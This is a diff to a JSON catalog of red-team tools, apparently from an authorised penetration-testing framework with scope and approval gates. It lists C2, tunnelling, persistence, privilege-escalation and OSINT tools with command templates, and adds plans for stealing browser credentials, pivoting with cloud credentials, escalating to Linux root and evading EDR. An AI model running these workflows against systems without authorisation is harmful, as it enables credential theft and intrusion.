+    {
+      "id": "emp3r0r",
+      "name": "emp3r0r",
+      "category": "c2",
+      "subcategory": "C2 框架",
+      "summary": "Linux 优先的 C2，自带模块化后渗透",
+      "upstream": "https://github.com/jm33-m0/emp3r0r",
+      "license": "GPL-3.0",
+      "side": "both",
+      "platform": "linux",
+      "noise": 4,
+      "tier": "roe",
+      "risk": "high",
+      "integration": {
+        "kind": "external",
+        "ref": "./emp3r0r"
+      },
+      "attck": [
+        "T1071"
+      ]
+    },
+    {
+      "id": "wireguard",
+      "name": "WireGuard",
+      "category": "covert",
+      "subcategory": "加密隧道",
+      "summary": "轻量内核态隧道，做通道底座而非穿透",
+      "upstream": "https://github.com/WireGuard/wireguard-tools",
+      "license": "GPL-2.0",
+      "side": "operator",
+      "platform": "any",
+      "noise": 0,
+      "tier": "open",
+      "risk": "low",
+      "integration": {
+        "kind": "external",
+        "ref": "wg-quick"
+      },
+      "usage": [
+        "wg-quick up {{iface}}",
+        "wg show"
+      ],
+      "attck": [
+        "T1572"
+      ]
+    },
+    {
+      "id": "nps",
+      "name": "nps",
+      "category": "covert",
+      "subcategory": "隧道与服务端",
+      "summary": "带 Web 管理端的反向代理/隧道",
+      "upstream": "https://github.com/ehang-io/nps",
+      "license": "unknown",
+      "side": "operator",
+      "platform": "cross",
+      "noise": 3,
+      "tier": "roe",
+      "risk": "medium",
+      "integration": {
+        "kind": "external",
+        "ref": "nps"
+      },
+      "usage": [
+        "nps start --web_port={{web_port}} --bridge_port={{bridge_port}}"
+      ],
+      "attck": [
+        "T1572"
+      ]
+    },
+    {
+      "id": "dnscat2",
+      "name": "dnscat2",
+      "category": "covert",
+      "subcategory": "DNS 隧道",
+      "summary": "把命令通道塞进 DNS 查询，穿出口管控",
+      "upstream": "https://github.com/iagox86/dnscat2",
+      "license": "unknown",
+      "side": "both",
+      "platform": "cross",
+      "noise": 3,
+      "tier": "roe",
+      "risk": "high",
+      "integration": {
+        "kind": "external",
+        "ref": "ruby dnscat2.rb"
+      },
+      "usage": [
+        "ruby dnscat2.rb {{domain}} --secret={{secret}}"
+      ],
+      "attck": [
+        "T1071.004"
+      ]
+    },
+    {
+      "id": "ghunt",
+      "name": "GHunt",
+      "category": "exposure",
+      "subcategory": "邮箱 OSINT",
+      "summary": "从 Gmail 地址推导 Google 账号、服务与公开资料",
+      "upstream": "https://github.com/mxrch/GHunt",
+      "license": "AGPL-3.0",
+      "side": "operator",
+      "platform": "any",
+      "noise": 0,
+      "tier": "open",
+      "risk": "low",
+      "integration": {
+        "kind": "external",
+        "ref": "ghunt"
+      },
+      "usage": [
+        "ghunt email {{email}}"
+      ],
+      "attck": [
+        "T1589.002"
+      ]
+    },
+    {
+      "id": "sherlock",
+      "name": "Sherlock",
+      "category": "exposure",
+      "subcategory": "用户名 OSINT",
+      "summary": "跨站点用户名检索，定位公开账号",
+      "upstream": "https://github.com/sherlock-project/sherlock",
+      "license": "MIT",
+      "side": "operator",
+      "platform": "any",
+      "noise": 0,
+      "tier": "open",
+      "risk": "low",
+      "integration": {
+        "kind": "external",
+        "ref": "sherlock"
+      },
+      "usage": [
+        "sherlock {{username}} --csv --folderoutput {{out}}"
+      ],
+      "attck": [
+        "T1589.001"
+      ]
+    },
+    {
+      "id": "maigret",
+      "name": "Maigret",
+      "category": "exposure",
+      "subcategory": "用户名 OSINT",
+      "summary": "用户名深挖：账号、简介、关联标识与报告",
+      "upstream": "https://github.com/soxoj/maigret",
+      "license": "MIT",
+      "side": "operator",
+      "platform": "any",
+      "noise": 0,
+      "tier": "open",
+      "risk": "low",
+      "integration": {
+        "kind": "external",
+        "ref": "maigret"
+      },
+      "usage": [
+        "maigret {{username}} --html --folderoutput {{out}}"
+      ],
+      "attck": [
+        "T1589.001"
+      ]
+    },
+    {
+      "id": "spiderfoot",
+      "name": "SpiderFoot",
+      "category": "exposure",
+      "subcategory": "OSINT 编排",
+      "summary": "自动化的域名/邮箱/组织情报收集与关联",
+      "upstream": "https://github.com/smicallef/spiderfoot",
+      "license": "MIT",
+      "side": "operator",
+      "platform": "any",
+      "noise": 1,
+      "tier": "open",
+      "risk": "low",
+      "integration": {
+        "kind": "external",
+        "ref": "sf.py"
+      },
+      "usage": [
+        "python3 sf.py -l 127.0.0.1:{{port}}"
+      ],
+      "attck": [
+        "T1593"
+      ]
+    },
+    {
+      "id": "socialscan",
+      "name": "socialscan",
+      "category": "exposure",
+      "subcategory": "账号存在性",
+      "summary": "邮箱/用户名在主流站点的注册存在性检查",
+      "upstream": "https://github.com/iojw/socialscan",
+      "license": "MIT",
+      "side": "operator",
+      "platform": "any",
+      "noise": 0,
+      "tier": "open",
+      "risk": "low",
+      "integration": {
+        "kind": "external",
+        "ref": "socialscan"
+      },
+      "usage": [
+        "socialscan {{email}} {{username}}"
+      ],
+      "attck": [
+        "T1589.002"
+      ]
+    },
+    {
+      "id": "epieos",
+      "name": "Epieos",
+      "category": "exposure",
+      "subcategory": "邮箱/电话查询",
+      "summary": "在线邮箱与电话归属查询（网页服务，留存策略见 #breach）",
+      "upstream": "https://epieos.com",
+      "license": "service",
+      "side": "operator",
+      "platform": "any",
+      "noise": 0,
+      "tier": "open",
+      "risk": "low",
+      "integration": {
+        "kind": "manual",
+        "ref": "docs/ARSENAL.md#breach"
+      },
+      "attck": [
+        "T1589.002"
+      ]
+    },
+    {
+      "id": "sharppersist",
+      "name": "SharPersist",
+      "category": "persistence",
+      "subcategory": "Windows 持久化",
+      "summary": "计划任务/服务/注册表/启动项的统一封装与清理",
+      "upstream": "https://github.com/mandiant/SharPersist",
+      "license": "BSD-3-Clause",
+      "side": "target",
+      "platform": "windows",
+      "noise": 3,
+      "tier": "roe",
+      "risk": "high",
+      "integration": {
+        "kind": "external",
+        "ref": "SharPersist.exe"
+      },
+      "usage": [
+        "SharPersist.exe -t schtask -c \"{{cmd}}\" -n \"{{name}}\" -m add"
+      ],
+      "attck": [
+        "T1053.005"
+      ]
+    },
+    {
+      "id": "rengine",
+      "name": "reconFTW",
+      "category": "automate",
+      "subcategory": "扫描编排",
+      "summary": "Web 资产发现流水线（子域→端口→截图→漏洞）",
+      "upstream": "https://github.com/yogeshojha/rengine",
+      "license": "GPL-3.0",
+      "side": "operator",
+      "platform": "any",
+      "noise": 3,
+      "tier": "roe",
+      "risk": "medium",
+      "integration": {
+        "kind": "external",
+        "ref": "rengine"
+      },
+      "attck": [
+        "T1595"
+      ]
+    },
+    {
+      "id": "prowler",
+      "name": "Prowler",
+      "category": "automate",
+      "subcategory": "云基线审计",
+      "summary": "多云安全基线检查，产出可复核的合规证据",
+      "upstream": "https://github.com/prowler-cloud/prowler",
+      "license": "Apache-2.0",
+      "side": "operator",
+      "platform": "any",
+      "noise": 1,
+      "tier": "open",
+      "risk": "low",
+      "integration": {
+        "kind": "external",
+        "ref": "prowler"
+      },
+      "usage": [
+        "prowler aws --profile {{profile}} -M csv json-ocsf"
+      ],
+      "attck": [
+        "T1526"
+      ]
+    },
+    {
+      "id": "masscan",
+      "name": "masscan",
+      "category": "automate",
+      "subcategory": "高速端口扫描",
+      "summary": "全网段异步扫描，先拿开放面再交给精细扫描",
+      "upstream": "https://github.com/robertdavidgraham/masscan",
+      "license": "AGPL-3.0",
+      "side": "target",
+      "platform": "cross",
+      "noise": 4,
+      "tier": "roe",
+      "risk": "medium",
+      "integration": {
+        "kind": "external",
+        "ref": "masscan"
+      },
+      "usage": [
+        "masscan {{cidr}} -p{{ports}} --rate {{rate}} -oJ {{out}}/masscan.json"
+      ],
+      "attck": [
+        "T1595.001"
+      ]
+    },
+    {
+      "id": "amass",
+      "name": "OWASP Amass",
+      "category": "automate",
+      "subcategory": "攻击面枚举",
+      "summary": "被动+主动子域与资产图谱",
+      "upstream": "https://github.com/owasp-amass/amass",
+      "license": "Apache-2.0",
+      "side": "operator",
+      "platform": "cross",
+      "noise": 2,
+      "tier": "open",
+      "risk": "low",
+      "integration": {
+        "kind": "external",
+        "ref": "amass"
+      },
+      "usage": [
+        "amass enum -d {{domain}} -o {{out}}/amass.txt"
+      ],
+      "attck": [
+        "T1590.002"
+      ]
+    },
+    {
+      "id": "speakeasy",
+      "name": "Speakeasy",
+      "category": "implant",
+      "subcategory": "模拟执行",
+      "summary": "用户态模拟执行 PE/shellcode，提取 API 调用与 IOC",
+      "upstream": "https://github.com/mandiant/speakeasy",
+      "license": "Apache-2.0",
+      "side": "operator",
+      "platform": "any",
+      "noise": 0,
+      "tier": "open",
+      "risk": "low",
+      "integration": {
+        "kind": "external",
+        "ref": "speakeasy"
+      },
+      "usage": [
+        "speakeasy -t {{bin}} -o {{out}}/speakeasy.json"
+      ],
+      "attck": [
+        "T1106"
+      ]
+    },
+    {
+      "id": "malwoverview",
+      "name": "Malwoverview",
+      "category": "implant",
+      "subcategory": "样本情报",
+      "summary": "聚合 VirusTotal/MalwareBazaar 等情报的 CLI",
+      "upstream": "https://github.com/alexandreborges/malwoverview",
+      "license": "GPL-3.0",
+      "side": "operator",
+      "platform": "any",
+      "noise": 0,
+      "tier": "open",
+      "risk": "low",
+      "integration": {
+        "kind": "external",
+        "ref": "malwoverview"
+      },
+      "usage": [
+        "malwoverview -H {{sha256}}"
+      ],
+      "attck": [
+        "T1596"
+      ]
+    },
+    {
+      "id": "chaosblade",
+      "name": "ChaosBlade",
+      "category": "resilience",
+      "subcategory": "故障注入",
+      "summary": "CPU/网络/磁盘故障注入，验证限流与降级",
+      "upstream": "https://github.com/chaosblade-io/chaosblade",
+      "license": "Apache-2.0",
+      "side": "operator",
+      "platform": "any",
+      "noise": 0,
+      "tier": "lab",
+      "risk": "medium",
+      "integration": {
+        "kind": "external",
+        "ref": "blade"
+      },
+      "usage": [
+        "blade create cpu load --cpu-percent 80"
+      ],
+      "attck": [
+        "T1499"
+      ]
+    },
+    {
+      "id": "traitor",
+      "name": "traitor",
+      "category": "credential",
+      "subcategory": "Linux 提权",
+      "summary": "一条命令枚举并尝试常见 Linux 提权路径",
+      "upstream": "https://github.com/liamg/traitor",
+      "license": "MIT",
+      "side": "target",
+      "platform": "linux",
+      "noise": 3,
+      "tier": "roe",
+      "risk": "high",
+      "integration": {
+        "kind": "external",
+        "ref": "traitor"
+      },
+      "usage": [
+        "./traitor -a"
+      ],
+      "attck": [
+        "T1068"
+      ]
     }
   ],
   "plans": [
@@ -3104,6 +4140,238 @@
             "实测 RTO",
             "不可恢复比例与差距项",
             "整改项已登记"
+          ]
+        }
+      ]
+    },
+    {
+      "id": "cloud-credential-pivot",
+      "title": "云凭据到横向",
+      "trigger": "拿到云 AK/SK 或实例角色，需要确认能读到什么、能走到哪",
+      "category": "credential",
+      "phases": [
+        {
+          "key": "enum",
+          "title": "身份与权限边界",
+          "gate": "scope",
+          "intent": "先确认调用身份、可读资源与提权路径",
+          "resources": [
+            "cloudfox",
+            "aws-cli",
+            "prowler"
+          ],
+          "exit": [
+            "调用身份已确认",
+            "可读资源与提权路径已落库"
+          ]
+        },
+        {
+          "key": "harvest",
+          "title": "仓库与镜像取凭据",
+          "gate": "scope",
+          "intent": "从代码/镜像/日志里找硬编码凭据",
+          "resources": [
+            "trufflehog",
+            "gitleaks"
+          ],
+          "exit": [
+            "凭据来源与归属已标注",
+            "未验证凭据不进入复用"
+          ]
+        },
+        {
+          "key": "validate",
+          "title": "凭据有效性",
+          "gate": "approval",
+          "intent": "最小尝试验证，不做锁定式爆破",
+          "resources": [
+            "nxc"
+          ],
+          "exit": [
+            "有效性有结论",
+            "失败尝试次数已记录"
+          ]
+        },
+        {
+          "key": "pivot",
+          "title": "通道与出口",
+          "gate": "approval",
+          "intent": "把云上执行点接进横向通道",
+          "resources": [
+            "ligolo-proxy",
+            "chisel"
+          ],
+          "exit": [
+            "通道可用",
+            "出口与流量路径已固定"
+          ]
+        }
+      ]
+    },
+    {
+      "id": "browser-session-harvest",
+      "title": "浏览器会话与凭据回收",
+      "trigger": "已控制主机，需要回收浏览器保存的口令、Cookie 与 DPAPI 主密钥",
+      "category": "credential",
+      "phases": [
+        {
+          "key": "collect",
+          "title": "采集制品",
+          "gate": "scope",
+          "intent": "按用户/浏览器取库文件与主密钥",
+          "resources": [
+            "sharpweb",
+            "donpapi"
+          ],
+          "exit": [
+            "制品清单与归属用户已记录",
+            "原始文件只读副本已留存"
+          ]
+        },
+        {
+          "key": "decrypt",
+          "title": "离线解密",
+          "gate": "scope",
+          "intent": "在隔离环境解密，不碰目标进程",
+          "resources": [
+            "pypykatz",
+            "sharpdpapi"
+          ],
+          "exit": [
+            "解密结果与来源一一对应",
+            "失败项已标注原因"
+          ]
+        },
+        {
+          "key": "reuse",
+          "title": "会话复用",
+          "gate": "approval",
+          "intent": "仅对作用域内资产验证会话有效性",
+          "resources": [
+            "nxc"
+          ],
+          "exit": [
+            "复用范围与次数已记录",
+            "过期会话已丢弃"
+          ]
+        }
+      ]
+    },
+    {
+      "id": "linux-privesc-root",
+      "title": "Linux 提权到 root",
+      "trigger": "已有 Linux 低权限 shell，目标是 root 与可复核的持久化",
+      "category": "credential",
+      "phases": [
+        {
+          "key": "enum",
+          "title": "本机枚举",
+          "gate": "scope",
+          "intent": "内核/SUID/capabilities/cron/sudo 全量过一遍",
+          "resources": [
+            "peass",
+            "traitor"
+          ],
+          "exit": [
+            "每条可疑项有结论",
+            "误报项已标注"
+          ]
+        },
+        {
+          "key": "creds",
+          "title": "本机凭据",
+          "gate": "scope",
+          "intent": "配置、历史、内存里的口令与密钥",
+          "resources": [
+            "lazagne",
+            "mimipenguin"
+          ],
+          "exit": [
+            "凭据已去重",
+            "来源文件已记录"
+          ]
+        },
+        {
+          "key": "escalate",
+          "title": "提权",
+          "gate": "approval",
+          "intent": "按证据选最小可行路径",
+          "resources": [
+            "traitor",
+            "peass"
+          ],
+          "exit": [
+            "拿到 root 或明确不可行",
+            "利用步骤可复现"
+          ]
+        },
+        {
+          "key": "persist",
+          "title": "持久化与清理",
+          "gate": "approval",
+          "intent": "只建可复核、可清理的入口",
+          "resources": [
+            "systemd-timer",
+            "ssh-authorized-keys"
+          ],
+          "exit": [
+            "入口与清理命令成对记录",
+            "清理演练已通过"
+          ]
+        }
+      ]
+    },
+    {
+      "id": "edr-evasion-lab",
+      "title": "EDR 免杀实验闭环",
+      "trigger": "需要在隔离环境验证载荷对抗 EDR 的检出率，并留下可复现的结论",
+      "category": "evasion",
+      "phases": [
+        {
+          "key": "build",
+          "title": "构造载荷",
+          "gate": "lab",
+          "intent": "最小功能的 loader，不做破坏性动作",
+          "resources": [
+            "artex-payload",
+            "donut",
+            "srdi"
+          ],
+          "exit": [
+            "载荷可运行",
+            "功能与副作用已声明"
+          ]
+        },
+        {
+          "key": "obfuscate",
+          "title": "加壳与变形",
+          "gate": "lab",
+          "intent": "编码/打包/模板化，改变静态与内存特征",
+          "resources": [
+            "garble",
+            "sgn",
+            "upx",
+            "inceptor"
+          ],
+          "exit": [
+            "每轮只改一个变量",
+            "产物哈希已记录"
+          ]
+        },
+        {
+          "key": "validate",
+          "title": "检出验证",
+          "gate": "lab",
+          "intent": "静态规则 + 行为模拟 + 内存扫描三方对齐",
+          "resources": [
+            "capa",
+            "yara",
+            "pe-sieve",
+            "speakeasy"
+          ],
+          "exit": [
+            "检出面已量化",
+            "失败样本留存供复盘"
           ]
         }
       ]
